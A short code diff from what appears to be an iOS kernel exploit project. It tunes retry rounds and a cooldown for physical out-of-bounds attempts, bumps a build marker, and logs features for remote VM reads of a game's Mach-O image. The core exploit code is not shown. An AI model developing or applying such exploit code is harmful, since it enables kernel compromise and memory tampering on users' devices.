@@ -126,6 +126,9 @@ kern_return_t pe_v1(void) {
             return KERN_FAILURE;
         }
         LOG_K("pe_v1: 第 %d/%d 轮物理 OOB 尝试", round + 1, max_rounds);
+        if (round > 0) {
+            usleep(800 * 1000);   /* 两轮之间冷却 0.8s，让 socket/映射状态沉淀一下 */
+        }
         // again, only for A18
         /*
         if (g_ctx.is_a18_devices) {
@@ -742,7 +745,8 @@ int clearsword_run(void) {
     ds_log_open_file();
 
     /* 版本标记：一眼确认装的是哪个包 */
-    LOG_K("################ BUILD 36 ################");
+    LOG_K("################ BUILD 37 ################");
+    LOG_K("# build: 37  stageH=1  oob_rounds=%d", 4);
     LOG_K("# features: lara vm.m 移植（vmgetptr + vmcreateshmemwithobj）");
     LOG_K("#         + 多页窗口读 vm_map_window / vm_read_remote");
     LOG_K("#         + 阶段 G：游戏 Mach-O 头 + LC_SEGMENT_64 段表");
@@ -765,7 +769,7 @@ int clearsword_run(void) {
     memset(&g_offsets, 0, sizeof(g_offsets));
     memset(&g_ctx, 0, sizeof(g_ctx));
     kwr_reset_fault();
-    g_ctx.oob_max_attempts = 2;
+    g_ctx.oob_max_attempts = 4;
     // 2 pages
     g_ctx.target_file_size = vm_page_size * 2;
     g_ctx.oob_offset = 0x100;
